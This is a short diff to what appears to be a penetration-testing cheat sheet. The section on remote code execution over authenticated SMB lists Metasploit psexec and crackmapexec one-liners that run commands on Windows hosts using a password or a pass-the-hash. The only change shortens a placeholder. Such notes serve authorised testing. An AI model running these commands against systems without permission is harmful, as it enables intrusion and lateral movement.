@@ -47,7 +47,7 @@ cd /mnt/<mount_point> && ls -als
 ```
 ## RCE With Authenticated SMB
 RCE can be achieved with known credentials or hash:
-+ `msfconsole -q -x "use windows/smb/psexec;set RHOSTS <IP>; set SMBDomain <DOMAIN, I.e. WORKGROUP>;set SMBUser <username>; set SMBPass <password>; run"`
++ `msfconsole -q -x "use windows/smb/psexec;set RHOSTS <IP>; set SMBDomain <DOMAIN>;set SMBUser <username>; set SMBPass <password>; run"`
 + `msfconsole -q -x "use windows/smb/psexec;set RHOSTS <IP>; set SMBDomain <DOMAIN>;set SMBUser <username>; set SMBPass <password>; run"`
 + `crackmapexec smb -u <username> -p <password> -x <CMD> <IP>`
 + `crackmapexec smb -u <username> -H <hash> -x '<CMD>' <IP>`
